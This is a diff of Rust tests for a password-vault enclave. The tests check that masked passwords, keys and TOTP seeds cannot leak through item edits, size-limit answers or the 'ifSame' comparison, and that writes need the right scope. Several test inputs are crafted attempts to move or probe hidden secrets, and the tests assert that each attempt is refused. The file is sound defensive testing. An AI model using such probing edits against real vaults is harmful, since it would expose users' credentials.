+    let string = |v: &Value| json!({"type": "string", "string": v});
+    let concealed = |v: &Value| json!({"type": "concealed", "concealed": v});
+    let login = |value: &Value, designation: &str| json!({"id": "x", "name": "x", "fieldType": "password", "designation": designation, "value": value});
+    let refused: [Vec<(String, Value)>; 13] = [
+        // In its field, as another type or no longer guarded.
+        vec![(value(0), string(&key))],
+        vec![(value(0) + "/type", json!("string"))],
+        vec![("/sections/0/fields/1/guarded".into(), json!(false))],
+        vec![("/sections/0/fields/3/guarded".into(), Value::Null)],
+        vec![(value(1), concealed(&text))],
+        vec![(value(3) + "/type", json!("string"))],
+        // In another field.
+        vec![(value(0), concealed(&json!("x"))), (value(2), string(&key))],
+        vec![(value(1), string(&json!("x"))), (value(2), string(&text))],
+        vec![("/loginFields/1/value".into(), json!("new")), (value(0), concealed(&json!(MASKED_PASSWORD)))],
+        vec![("/loginFields/1/value".into(), json!("new")), (value(2), string(&json!(MASKED_PASSWORD)))],
+        vec![("/passwordHistory".into(), json!([])), (value(0), concealed(&json!("aside-masked:/passwordHistory/0/password")))],
+        // A login field that is no password's.
+        vec![("/loginFields/1".into(), login(&json!(MASKED_PASSWORD), "other"))],
+        // `reveal` gives out no value of an SSH key field, so nothing else may either.
+        vec![(value(4) + "/concealed", json!("")), ("/loginFields/1/value".into(), stray)],
+    ];
+    for places in refused {
+        let mut edited = e.item.clone();
+        for (place, value) in &places {
+            match edited.pointer_mut(place) {
+                Some(at) => *at = value.clone(),
+                None => panic!("{place}"),
+            }
+        }
+        assert_eq!(e.refused(&edited, json!({})).await, cannot_move, "{places:?}");
+    }
+    // What the edit code does: a text field's value into the history, an earlier password into a new login field, fields
+    // at other positions, and a field that becomes guarded.
+    let mut edited = e.item.clone();
+    edited["passwordHistory"] = json!([{"password": key, "lastUsedDate": 6}, {"password": MASKED_PASSWORD, "lastUsedDate": 5}, {"password": plain, "lastUsedDate": 3}]);
+    edited["loginFields"][1] = login(&json!("aside-masked:/passwordHistory/0/password"), "password");
+    let fields = edited["sections"][0]["fields"].as_array_mut().unwrap();
+    fields.remove(2);
+    fields[0]["value"]["concealed"] = json!("generated");
+    fields.reverse();
+    let saved = e.opened(&e.write(&edited, json!({})).await.unwrap());
+    let history: Vec<_> = saved["passwordHistory"].as_array().unwrap().iter().map(|entry| entry["password"].as_str().unwrap()).collect();
+    assert_eq!((&saved["loginFields"][1]["value"], history), (&json!("older"), vec!["private-key", "hunter2-secret", "private-plain"]));
+    assert_eq!(saved["sections"][0]["fields"][1]["value"]["creditCardNumber"], "4242424242424242");
+    let mut edited = e.item.clone();
+    edited["sections"][0]["fields"][2]["guarded"] = json!(true);
+    e.write(&edited, json!({})).await.unwrap();
+}
+
+/// The size answer is the same whatever the hidden values are, and comes before anything they decide.
+#[tokio::test]
+async fn k4b_the_size_answer_tells_nothing_of_a_hidden_value() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let of = |password: usize| {
+        // The same row size, with the length moved between the two hidden values.
+        let mut payload = login_payload();
+        payload["loginFields"][1]["value"] = json!("p".repeat(password));
+        payload["notes"] = json!("n".repeat(4_000 - password));
+        Edit::of(&node, &dev, dev.item("item-1", VAULT, "001", payload))
+    };
+    let (short, long) = (of(8).await, of(3_000).await);
+    let before = w.store.keys(LOG, "v1/").len();
+    for e in [&short, &long] {
+        // Repeated, a mask would multiply a length only the enclave knows until it passed the limit, or did not.
+        let mut repeated = e.item.clone();
+        repeated["passwordHistory"] = (0..100).map(|i| json!({"password": MASKED_PASSWORD, "lastUsedDate": i})).collect();
+        assert_eq!(e.refused(&repeated, json!({})).await, "masked value in two places");
+        // Too large before any mask is looked up, or the row is opened.
+        let mut large = e.item.clone();
+        large["tags"] = json!(["t".repeat(256 * 1024)]);
+        large["notes"] = json!("aside-masked:/nowhere");
+        assert_eq!(e.refused(&large, json!({})).await, "item is too large");
+        assert_eq!(e.refused(&large, json!({"itemHash": "another"})).await, "item is too large");
+    }
+    let mut answers = vec![];
+    for e in [&short, &long] {
+        for tags in [251_000, 252_000, 253_000, 254_000, 255_000, 256_000, 257_000] {
+            let mut item = e.item.clone();
+            item["tags"] = json!(["t".repeat(tags)]);
+            answers.push(e.write(&item, json!({})).await.is_ok());
+        }
+    }
+    assert_eq!(answers[..7], answers[7..]);
+    assert!(answers.contains(&true) && answers.contains(&false), "{answers:?}");
+    assert_eq!(w.store.keys(LOG, "v1/").len(), before + answers.iter().filter(|ok| **ok).count());
+}
+
+/// S1: an item still under the vault's earlier key is written under the current one.
+#[tokio::test]
+async fn s1_item_write_uses_the_current_vault_key() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let (row, _) = dev.item("item-1", VAULT, "001", login_payload());
+    let e = Edit::of(&node, &dev, (row, dev.access(VAULT, 3))).await;
+    let out = e.write(&e.item, json!({})).await.unwrap();
+    assert_eq!(out["kv"], 3);
+    assert_eq!(e.opened(&out)["loginFields"][1]["value"], "hunter2-secret");
+    let out = call(&node, "itemWrite", json!({"userId": USER, "accessRow": dev.access(VAULT, 3), "vaultId": VAULT, "itemId": "new", "item": {"category": "001"}})).await.unwrap();
+    assert_eq!(out["kv"], 3);
+    assert_eq!(dev.open_written(&out, VAULT, "new"), r#"{"category":"001"}"#);
+}
+
+#[tokio::test]
+async fn k4b_create() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let create = |item: Value, more: Value| {
+        let mut body = json!({"userId": USER, "accessRow": dev.access(VAULT, 1), "vaultId": VAULT, "itemId": "item-new", "item": item});
+        body.as_object_mut().unwrap().extend(more.as_object().unwrap().clone());
+        let node = &node;
+        async move { call(node, "itemWrite", body).await }
+    };
+    let mut item = login_payload();
+    item["category"] = json!("001");
+    let out = create(item.clone(), json!({})).await.unwrap();
+    assert_eq!((&out["baseRevision"], &out["kv"]), (&json!(0), &json!(1)));
+    assert_eq!(dev.open_written(&out, VAULT, "item-new"), item.to_string());
+    let detail = last_detail(&w, &dev);
+    assert_eq!((&detail["kind"], &detail["itemId"], &detail["change"]), (&json!("itemWrite"), &json!("item-new"), &json!("create")));
+    assert!(!detail.to_string().contains("hunter2"));
+    // The lease asks for saved cards (`askCategories`); a new one hands nothing out.
+    create(json!({"category": "002", "title": "Visa"}), json!({"itemRow": null})).await.unwrap();
+
+    let refused = |r: Result<Value, cave_core::error::VaultError>| {
+        let e = r.unwrap_err();
+        assert_eq!(e.code, Code::Invalid);
+        e.message
+    };
+    // No row, so no mask means anything.
+    let with = |place: &str, value: Value| {
+        let mut item = item.clone();
+        *item.pointer_mut(place).unwrap() = value;
+        item
+    };
+    assert_eq!(refused(create(with("/loginFields/1/value", json!(MASKED_PASSWORD)), json!({})).await), "a new item cannot hold a masked value");
+    assert_eq!(refused(create(with("/sections/0/fields/0/value/totp", json!("otpauth://aside-masked:/x")), json!({})).await), "a new item cannot hold a masked value");
+    assert_eq!(refused(create(with("/title", json!(MASKED_PASSWORD)), json!({})).await), "masked value in a visible field");
+    assert_eq!(refused(create(with("/category", Value::Null), json!({})).await), "missing item.category");
+    // An update without its row is not a new item.
+    for update in [json!({"itemHash": "h"}), json!({"change": "trash"}), json!({"ifSame": {"mask": MASKED_PASSWORD, "value": "x", "item": item}})] {
+        assert_eq!(refused(create(item.clone(), update).await), "missing itemRow");
+    }
+    assert_eq!(refused(create(item.clone(), json!({"itemId": ""})).await), "bad itemId");
+    assert_eq!(refused(create(item.clone(), json!({"itemId": 7})).await), "missing itemId");
+    assert_eq!(refused(create(item.clone(), json!({"accessRow": dev.access("vault-2", 1)})).await), "access row is for another vault");
+    let other_vault = create(item.clone(), json!({"vaultId": "vault-2", "accessRow": dev.access("vault-2", 1)})).await;
+    assert_eq!(code(other_vault), Code::Forbidden);
+    // 256 KiB, as written.
+    let notes = |n: usize| with("/notes", json!("n".repeat(n)));
+    let room = 256 * 1024 - with("/notes", json!("")).to_string().len();
+    create(notes(room), json!({})).await.unwrap();
+    assert_eq!(refused(create(notes(room + 1), json!({})).await), "item is too large");
+}
+
+/// `change` only names the log entry: the item is written as an update writes it.
+#[tokio::test]
+async fn k4b_trash_is_named_in_the_log() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let e = Edit::login(&node, &dev).await;
+    let out = e.write(&e.item, json!({"change": "trash"})).await.unwrap();
+    assert_eq!(last_detail(&w, &dev)["change"], "trash");
+    let mut same = login_payload();
+    same["category"] = json!("001");
+    assert_eq!(e.text(&out), same.to_string());
+    for bad in [json!("update"), json!("create"), json!("Trash"), json!(true), Value::Null] {
+        assert_eq!(e.refused(&e.item, json!({"change": bad})).await, "change must be trash");
+    }
+}
+
+/// `ifSame`: a password the caller sent is compared inside the enclave. Both items must be writable, whichever is
+/// written, and the log does not say which was.
+#[tokio::test]
+async fn k4b_if_same_writes_the_other_item() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let e = Edit::login(&node, &dev).await;
+    let changed = |password: &str| {
+        let mut item = e.item.clone();
+        item["loginFields"][1]["value"] = json!(password);
+        item["passwordHistory"] = json!([{"password": MASKED_PASSWORD, "lastUsedDate": 5}]);
+        item
+    };
+    let if_same = |password: &str| json!({"ifSame": {"mask": MASKED_PASSWORD, "value": password, "item": e.item}});
+    let mut seen = vec![];
+    for (password, history) in [("hunter2-secret", Value::Null), ("another", json!([{"password": "hunter2-secret", "lastUsedDate": 5}])), ("", json!([{"password": "hunter2-secret", "lastUsedDate": 5}]))] {
+        let out = e.write(&changed(password), if_same(password)).await.unwrap();
+        let saved = e.opened(&out);
+        assert_eq!(saved["passwordHistory"], history, "{password}");
+        assert_eq!(saved["loginFields"][1]["value"], password);
+        let mut detail = last_detail(&w, &dev);
+        detail["capability"] = Value::Null;
+        seen.push((out.as_object().unwrap().keys().cloned().collect::<Vec<_>>(), detail));
+    }
+    assert_eq!((&seen[0], &seen[0]), (&seen[1], &seen[2]));
+
+    // Either item is refused for the same faults, equal or not.
+    let mut leaks = e.item.clone();
+    leaks["title"] = json!(MASKED_PASSWORD);
+    let mut moved = e.item.clone();
+    moved["urls"] = json!([]);
+    let mut large = e.item.clone();
+    large["tags"] = json!(["t".repeat(256 * 1024)]);
+    for (bad, message) in [(&leaks, "masked value in a visible field"), (&moved, "an item's sites cannot change here"), (&large, "item is too large"), (&json!(7), "item must be an object")] {
+        for password in ["hunter2-secret", "another"] {
+            assert_eq!(e.refused(bad, if_same(password)).await, message);
+            assert_eq!(e.refused(&changed(password), json!({"ifSame": {"mask": MASKED_PASSWORD, "value": password, "item": bad}})).await, message);
+        }
+    }
+    // The mask must stand for a hidden value of this row.
+    for mask in ["aside-masked:/title", "aside-masked:/loginFields/0/value", "aside-masked:/loginFields/9/value", "aside-masked:", "hunter2-secret"] {
+        assert_eq!(e.refused(&e.item, json!({"ifSame": {"mask": mask, "value": "Example", "item": e.item}})).await, "ifSame.mask does not match the saved item");
+    }
+    for (bad, message) in [(json!({}), "missing ifSame.item"), (Value::Null, "missing ifSame.item"), (json!({"item": e.item}), "missing mask"), (json!({"item": e.item, "mask": MASKED_PASSWORD}), "missing value"),
+        (json!({"item": e.item, "mask": MASKED_PASSWORD, "value": 7}), "missing value")]
+    {
+        assert_eq!(e.refused(&e.item, json!({"ifSame": bad})).await, message);
+    }
+}
+
+/// `ifSame` tells no more than `reveal`: a password that `reveal` gives to no page is not compared, and what `reveal`
+/// never gives out cannot be moved into the password's place to ask about it next.
+#[tokio::test]
+async fn k4b_if_same_asks_nothing_reveal_would_not_answer() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let history = json!([{"password": "hunter2-secret", "lastUsedDate": 5}]);
+    let never = json!([{"label": "", "url": "https://bank.example", "primary": true, "matchStrategy": 5}]);
+    let passkey = json!([{"credentialId": "c", "rpId": "bank.example", "keyValue": "private"}]);
+    for (urls, passkeys, compared) in [(never.clone(), json!([]), false), (json!([{"url": ""}]), json!([]), false), (never, passkey, true), (json!([]), json!([]), true), (json!([{"url": "bank.example"}]), json!([]), true)] {
+        let mut payload = login_payload();
+        payload["urls"] = urls.clone();
+        payload["passkeys"] = passkeys;
+        let e = Edit::of(&node, &dev, dev.item("item-1", VAULT, "001", payload)).await;
+        let mut item = e.item.clone();
+        item["loginFields"][1]["value"] = json!("hunter2-secret");
+        item["passwordHistory"] = json!([{"password": MASKED_PASSWORD, "lastUsedDate": 5}]);
+        let saved = e.opened(&e.write(&item, json!({"ifSame": {"mask": MASKED_PASSWORD, "value": "hunter2-secret", "item": e.item}})).await.unwrap());
+        assert_eq!(saved["passwordHistory"], if compared { Value::Null } else { history.clone() }, "{urls}");
+    }
+
+    let field = |id: &str, value: Value| json!({"id": id, "label": id, "value": value});
+    let mut payload = login_payload();
+    payload["passwordHistory"] = json!([{"password": "otpauth://totp/x?secret=GEZDGNBVGY3TQOJQ", "lastUsedDate": 4}]);
+    payload["passkeys"] = json!([{"credentialId": "c", "rpId": "example.com", "keyValue": "private"}]);
+    payload["sections"][0]["fields"].as_array_mut().unwrap().extend([
+        field("ssh", json!({"type": "sshKey", "sshKey": {"privateKey": "private"}, "string": "private", "concealed": "private"})),
+        field("seed", json!({"type": "totp", "totp": "GEZDGNBVGY3TQOJQ", "concealed": "private"})),
+        field("code", json!({"type": "concealed", "concealed": "otpauth://totp/x?secret=GEZDGNBVGY3TQOJQ"})),
+    ]);
+    let e = Edit::of(&node, &dev, dev.item("item-1", VAULT, "001", payload)).await;
+    let value = |field: usize, key: &str| format!("/sections/0/fields/{field}/value/{key}");
+    for source in ["/notes".to_string(), "/passwordHistory/0/password".into(), "/passkeys/0/keyValue".into(), "/unknownField/kept".into(), value(0, "totp"), value(1, "sshKey/privateKey"),
+        value(1, "string"), value(1, "concealed"), value(2, "totp"), value(2, "concealed"), value(3, "concealed")]
+    {
+        let mut edited = e.item.clone();
+        let mask = edited.pointer_mut(&source).unwrap().take();
+        assert!(mask.as_str().unwrap().contains("aside-masked:"), "{source}");
+        edited["loginFields"][1]["value"] = mask;
+        assert_eq!(e.refused(&edited, json!({})).await, "masked value cannot move to this field", "{source}");
+    }
+}
+
+/// `ifSame` answers for a login's password only: any other hidden value would be a way to guess it.
+#[tokio::test]
+async fn k4b_if_same_is_for_the_password_alone() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let hidden = |id: &str, value: Value| json!({"id": id, "label": id, "guarded": true, "value": value});
+    let mut payload = login_payload();
+    payload["category"] = json!("001");
+    payload["passwordHistory"] = json!([{"password": "older", "lastUsedDate": 4}]);
+    payload["loginFields"].as_array_mut().unwrap().push(json!({"id": "p2", "designation": "password", "fieldType": "password", "value": "second"}));
+    payload["sections"].as_array_mut().unwrap().extend([
+        json!({"id": "agent-fields", "label": "Details", "fields": [hidden("pin", json!({"type": "concealed", "concealed": "4921"}))]}),
+        json!({"id": "aside-account-maintenance", "label": "Maintenance", "fields": [
+            hidden("account-maintenance-meta", json!({"type": "string", "string": r#"{"previousPasswordEntry":4}"#})),
+            hidden("pending-password", json!({"type": "concealed", "concealed": "pending"}))]}),
+    ]);
+    let e = Edit::of(&node, &dev, dev.item("item-1", VAULT, "001", payload)).await;
+    let (agent, maintenance) = (e.item["sections"].as_array().unwrap().len() - 2, e.item["sections"].as_array().unwrap().len() - 1);
+    // The same edit as Aside's edit code builds it, with the new password and with the saved one: it writes one password
+    // field, and gives a field it adds a new id and a new generated value each time.
+    let built = |password: &str, history: Value, meta: &str, made: &str| {
+        let mut item = e.item.clone();
+        item["title"] = json!("Renamed");
+        item["loginFields"].as_array_mut().unwrap().truncate(2);
+        item["loginFields"][1]["value"] = json!(password);
+        item["passwordHistory"] = history;
+        let mut added = hidden(made, json!({"type": "concealed", "concealed": made}));
+        added["label"] = json!("Key");
+        item["sections"][agent]["fields"].as_array_mut().unwrap().push(added);
+        item["sections"][maintenance]["label"] = json!(if meta.is_empty() { "Maintenance" } else { "Account maintenance" });
+        if !meta.is_empty() {
+            item["sections"][maintenance]["fields"][0]["value"]["string"] = json!(meta);
+        }
+        item
+    };
+    let older = &e.item["passwordHistory"][0];
+    let item = built("new", json!([{"password": MASKED_PASSWORD, "lastUsedDate": 9}, older]), "{}", "made-1");
+    let kept = built(MASKED_PASSWORD, json!([older]), "", "made-2");
+    let same = |mask: &str, value: &str, other: &Value| json!({"ifSame": {"mask": mask, "value": value, "item": other}});
+    let saved = e.opened(&e.write(&item, same(MASKED_PASSWORD, "new", &kept)).await.unwrap());
+    assert_eq!((&saved["loginFields"][1]["value"], &saved["passwordHistory"][0]["password"]), (&json!("new"), &json!("hunter2-secret")));
+    let mut equal = item.clone();
+    equal["loginFields"][1]["value"] = json!("hunter2-secret");
+    let saved = e.opened(&e.write(&equal, same(MASKED_PASSWORD, "hunter2-secret", &kept)).await.unwrap());
+    assert_eq!((&saved["loginFields"][1]["value"], &saved["title"]), (&json!("hunter2-secret"), &json!("Renamed")));
+    assert_eq!(saved["passwordHistory"], json!([{"password": "older", "lastUsedDate": 4}]));
+    assert_eq!(saved["sections"][maintenance]["fields"][0]["value"]["string"], r#"{"previousPasswordEntry":4}"#);
+
+    // Every other hidden value of the item, a second password field included.
+    let password_only = "ifSame.mask must be the login's password";
+    let pin = format!("aside-masked:/sections/{agent}/fields/0/value/concealed");
+    let pending = format!("aside-masked:/sections/{maintenance}/fields/1/value/concealed");
+    for mask in ["aside-masked:/loginFields/2/value", "aside-masked:/passwordHistory/0/password", "aside-masked:/notes", "otpauth://aside-masked:/sections/0/fields/0/value/totp", &pin, &pending] {
+        assert_eq!(e.refused(&item, same(mask, "new", &kept)).await, password_only, "{mask}");
+    }
+    // `value` is the password `item` saves, and `ifSame.item` keeps the saved one and changes nothing else.
+    let password_change = "ifSame.item may differ from item only in the password";
+    assert_eq!(e.refused(&item, same(MASKED_PASSWORD, "hunter2-secret", &kept)).await, password_change);
+    assert_eq!(e.refused(&e.item, same(MASKED_PASSWORD, "hunter2-secret", &e.item)).await, password_change);
+    let edits: [(&str, Value); 12] = [
+        ("/title", json!("Another")),
+        ("/notes", json!("guess")),
+        ("/tags", json!(["seen"])),
+        ("/future", json!(1)),
+        ("/loginFields/0/value", json!("bob")),
+        ("/loginFields/1/value", json!("other")),
+        ("/loginFields/1/name", json!("pw")),
+        ("/sections/0/label", json!("x")),
+        (&format!("/sections/{agent}/fields/0/value/concealed"), json!("typed")),
+        (&format!("/sections/{agent}/fields/1/label"), json!("Other")),
+        (&format!("/sections/{agent}/fields/1/value"), json!({"type": "string", "string": "x"})),
+        (&format!("/sections/{maintenance}/fields/1/value/concealed"), json!("typed")),
+    ];
+    for (place, value) in edits {
+        let mut other = kept.clone();
+        match other.pointer_mut(place) {
+            Some(at) => *at = value,
+            None => other[&place[1..]] = value,
+        }
+        assert_eq!(e.refused(&item, same(MASKED_PASSWORD, "new", &other)).await, password_change, "{place}");
+    }
+    for list in ["loginFields", "sections"] {
+        let mut other = kept.clone();
+        other[list].as_array_mut().unwrap().pop();
+        assert_eq!(e.refused(&item, same(MASKED_PASSWORD, "new", &other)).await, password_change, "{list}");
+    }
+}
+
+/// An item that asks first is refused, with or without an approval: an approval names the site a value goes to, and a
+/// write has none. So are a card under a lease that asks for cards, and a legacy item without a bound category.
+#[tokio::test]
+async fn k4b_ask_items_are_refused() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    let ch = challenge(&node).await;
+    call(&node, "pin", json!({"userId": USER, "pin": dev.pin(&ch)})).await.unwrap();
+    let ch = challenge(&node).await;
+    let mut policy = default_policy(VAULT);
+    policy["askItems"] = json!(["item-1"]);
+    call(&node, "grant", json!({"userId": USER, "lease": dev.lease(&ch, "lease-1", "chain-1", T0 + 7 * types::DAY_MS, policy)})).await.unwrap();
+    for (i, rows) in [dev.item("item-1", VAULT, "001", login_payload()), dev.item("card-1", VAULT, "002", login_payload()), dev.legacy_item("item-2", VAULT, "001", login_payload())].into_iter().enumerate() {
+        let e = Edit::of(&node, &dev, rows).await;
+        assert_eq!(code(e.write(&e.item, json!({})).await), Code::ApprovalRequired);
+        let request = format!("req-{i}");
+        let approval = dev.approval(&request, &e.row, "https://example.com", T0 + 300_000);
+        call(&node, "approve", json!({"userId": USER, "approval": approval})).await.unwrap();
+        assert_eq!(code(e.write(&e.item, json!({"requestId": request})).await), Code::ApprovalRequired);
+    }
+}
+
+/// Only Cloud Vault's caller key and an `account` capability write items: the cloud browser's one cannot.
+#[tokio::test]
+async fn e7_item_write_needs_the_account_scope() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let e = Edit::login(&node, &dev).await;
+    for (scope, _) in cave_core::auth::SCOPE_METHODS {
+        let r = e.write(&e.item, json!({"capability": dev_capability_scoped(USER, T0, scope)})).await;
+        match scope {
+            "account" => assert!(r.is_ok()),
+            _ => assert_eq!(r.unwrap_err().message, "capability refused: scope", "{scope}"),
+        }
+    }
+    let services: Vec<_> = cave_core::auth::SERVICE_METHODS.iter().filter(|(_, m)| m.contains(&"itemWrite")).map(|(s, _)| *s).collect();
+    assert_eq!(services, ["cloud-vault"]);
 }
